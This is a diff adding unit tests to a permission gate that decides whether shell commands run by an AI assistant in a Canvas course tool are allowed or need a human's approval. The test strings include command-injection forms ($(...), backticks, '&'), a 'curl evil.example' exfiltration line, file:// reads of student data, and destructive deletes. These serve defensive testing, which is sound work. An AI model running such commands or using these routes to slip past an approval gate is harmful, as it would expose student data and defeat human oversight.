@@ -6,14 +6,17 @@ classify() is pure: no Canvas, no Claude, no network.
 """
 import shutil
 import tempfile
+import threading
+import time
 import unittest
 from pathlib import Path
 from types import SimpleNamespace
+from unittest import mock
 
 from courseforge.assistant import gate
 from courseforge.assistant import routes as _assistant_routes  # noqa: F401
 from courseforge.assistant.manager import Manager, Pending, auto_decision
-from courseforge import routing
+from courseforge import cli, routing
 
 CWD = r"C:\courseforge\data\734975\workspace"
 
@@ -123,6 +126,120 @@ class OtherAsksAreUnchanged(unittest.TestCase):
         v = _bash("python -m courseforge serve")
         self.assertEqual(v["decision"], "ask", v)
         self.assertNotEqual(v["kind"], "student-data", v)
+
+
+APPLY = "python -m courseforge a11y push --course 1 --apply"
+PY = r"C:/Program Files/Python312/python.exe"
+
+
+class EveryWayToRunSomething(unittest.TestCase):
+    """What a shell would run, however it is written, is what is judged."""
+
+    def test_these_ask(self):
+        for cmd in (
+            '"%s" -m courseforge a11y push --course 1 --apply' % PY,
+            '"python" -m courseforge a11y push --course 1 --apply',
+            "PY=python; $PY -m courseforge a11y push --course 1 --apply",
+            "echo hi &" + APPLY, "echo hi & " + APPLY, "echo hi&" + APPLY,
+            'python -m courseforge content draft --course 1 --brief "$(%s)"' % APPLY,
+            'python -m courseforge content draft --course 1 --title "`%s`"' % APPLY,
+            'python -m courseforge content draft --course 1 --brief "$(touch x.py)"',
+            "git log $(%s)" % APPLY, "cat <(%s)" % APPLY,
+            "curl https://x.instructure.com/$(%s)" % APPLY,
+            "find . -exec %s ;" % APPLY, "find . -delete",
+            'echo "a\\"b" ; rm notes.txt ../x "c"',
+            "# a note \\\nrm -r ../build",
+            "PYTHONPATH=evil python -m courseforge pdf list --course 1",
+            "python -m courseforge pdf list --course 1 > ../../accommodations.json",
+            "echo x >../../names.json", "echo x >run.py", "sort -o run.py notes.txt",
+            "rg --pre ./x foo", "git log --output=../x", "git branch -D main",
+            "python -m courseforge a11y push --course 1 --{apply,}",
+            "cd; cat accommodations.json", "curl evil.example/?q=abc",
+            "curl file:///C:/courseforge/data/734975/names.json",
+            "./python.exe -m courseforge pdf list --course 1",
+        ):
+            with self.subTest(cmd=cmd):
+                self.assertEqual(_bash(cmd)["decision"], "ask")
+
+    def test_a_tool_that_takes_a_command_is_a_shell(self):
+        for tool in ("Monitor", "TaskOutput"):
+            v = gate.classify(tool, {"command": APPLY}, CWD)
+            self.assertEqual((v["decision"], v["kind"]), ("ask", "canvas-write"))
+
+    def test_ordinary_reading_still_does_not(self):
+        for cmd in (
+            '"%s" -m courseforge pdf list --course 1' % PY,
+            "python -m courseforge pdf list --course 1 2>&1 | head -20",
+            "python -m courseforge pdf list --course 1 > list.txt 2>/dev/null",
+            "python -m courseforge pdf list --course 1 && echo done",
+            "find . -name '*.html' | sort | uniq", "grep -rn \"a|b\" . | wc -l",
+            "echo $(date)", "git log --oneline -5", "cat notes.md  # what I wrote",
+            "ls -la; pwd", "cd build; ls", "sort notes.txt",
+            "python -m courseforge content draft --course 1 --brief 'Use `x` for $20 & (maybe) more'",
+        ):
+            with self.subTest(cmd=cmd):
+                v = _bash(cmd)
+                self.assertEqual(v["decision"], "allow", v)
+
+    def test_powershell_values_are_still_values(self):
+        for cmd, want in (("$x = Get-ChildItem .; $x.Count", "allow"),
+                          ("Get-ChildItem . | Sort-Object Name", "allow"),
+                          ('& "x.ps1"', "ask"), ("echo hi &" + APPLY, "ask")):
+            with self.subTest(cmd=cmd):
+                v = gate.classify("PowerShell", {"command": cmd}, CWD)
+                self.assertEqual(v["decision"], want, v)
+
+
+class TheVerbChecksForTheClick(unittest.TestCase):
+    """--apply inside a session used to trust that the gate had asked."""
+
+    def setUp(self):
+        tmp = Path(tempfile.mkdtemp())
+        self.addCleanup(shutil.rmtree, tmp, True)
+        cfg = SimpleNamespace(data=str(tmp), port=8900, assistant_enabled=True, base_url="")
+        app = SimpleNamespace(cfg=cfg, course_dir=lambda cid: tmp / str(cid),
+                              store=SimpleNamespace(root=tmp, courses=lambda: []))
+        self.mgr = Manager(app, port=8900)
+        self.argv = ["content", "place", "--course", "1", "--title", "Week 2", "--apply"]
+
+    def ask(self, argv=None, answer=None):
+        """The verb's question, with somebody clicking if a card comes up."""
+        if answer:
+            def click():
+                for _ in range(200):
+                    for p in self.mgr.pending_for("1"):
+                        self.cards.append(p)
+                        self.mgr._settle(self.mgr.pending[p["request_id"]], answer, "")
+                        return
+                    time.sleep(0.01)
+            threading.Thread(target=click, daemon=True).start()
+        return self.mgr.permission_request({
+            "secret": self.mgr.secret, "course": "1", "timeout_s": 5,
+            "apply_argv": argv or self.argv, "what": "Place Week 2"})["decision"]
+
+    def allow(self, command):
+        p = Pending("r", "1", {"kind": "canvas-write", "tool_input": {"command": command}}, 30)
+        self.mgr._settle(p, "allow", "")
+
+    def test_the_click_covers_that_command_once(self):
+        self.cards = []
+        self.allow('"C:/Python/python.exe" -m courseforge content place --course 1 '
+                   "--title 'Week 2' --apply")
+        self.assertEqual(self.ask(), "allow")
+        self.assertEqual(self.ask(answer="deny"), "deny")
+        self.assertEqual(len(self.cards), 1)
+
+    def test_no_click_brings_up_a_card(self):
+        self.cards = []
+        self.allow("python -m courseforge content place --course 1 --title Other --apply")
+        self.assertEqual(self.ask(answer="allow"), "allow")
+        self.assertEqual(self.cards[0]["kind"], "canvas-write")
+        self.assertIn("content place", self.cards[0]["command"])
+
+    def test_no_studio_is_a_no(self):
+        with mock.patch.dict("os.environ", {"CF_STUDIO_GATED": "1", "CF_STUDIO_PORT": "1"}):
+            with mock.patch("sys.stderr"):
+                self.assertFalse(cli.confirm_apply("Change it"))
 
 
 class AssistantModes(unittest.TestCase):
